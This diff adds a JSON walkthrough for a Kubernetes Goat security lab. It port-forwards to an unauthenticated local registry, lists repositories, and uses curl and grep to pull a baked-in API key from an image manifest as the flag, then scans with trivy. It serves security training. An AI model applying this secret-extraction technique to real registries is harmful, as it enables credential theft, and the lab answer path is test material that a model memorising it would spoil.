@@ -1,0 +1,27 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again."
+  },
+  {
+    "title": "Open the registry tunnel (terminal 1)",
+    "cmd": "kubectl port-forward --address 127.0.0.1 svc/poor-registry-service 1235:5000",
+    "explain": "Leave it running. The service is in `default`, so no `-n`. Open a second terminal for the rest (export `KUBECONFIG` there if you use kubectl)."
+  },
+  {
+    "title": "List the repositories without logging in",
+    "cmd": "curl -s http://127.0.0.1:1235/v2/_catalog; echo",
+    "explain": "`madhuakula/k8s-goat-alpine` and `madhuakula/k8s-goat-users-repo`. `Connection refused` means the port-forward in terminal 1 has stopped."
+  },
+  {
+    "title": "Extract the API key from the image config",
+    "cmd": "curl -s http://127.0.0.1:1235/v2/madhuakula/k8s-goat-users-repo/manifests/latest | grep -o 'API_KEY=[^\"\\\\]*' | sort -u | cut -d= -f2-",
+    "explain": "Prints only the value (it starts with `k8s-goat-`): submit that, without the `API_KEY=` prefix. The value comes from an `ENV` line in the image history, so anyone who can pull the image can read it."
+  },
+  {
+    "title": "Record what is actually running, then scan",
+    "cmd": "kubectl get pods -A -o jsonpath='{range .items[*]}{.metadata.namespace}{\"/\"}{.metadata.name}{\"\\t\"}{.status.containerStatuses[*].imageID}{\"\\n\"}{end}' | head\ntrivy image --severity CRITICAL,HIGH madhuakula/k8s-goat-build-code:latest",
+    "explain": "Digests prove what ran; trivy's `Fixed Version` column becomes your recommendation. If `trivy` is not found, install it (`brew install trivy`); its first run downloads a vulnerability database."
+  }
+]
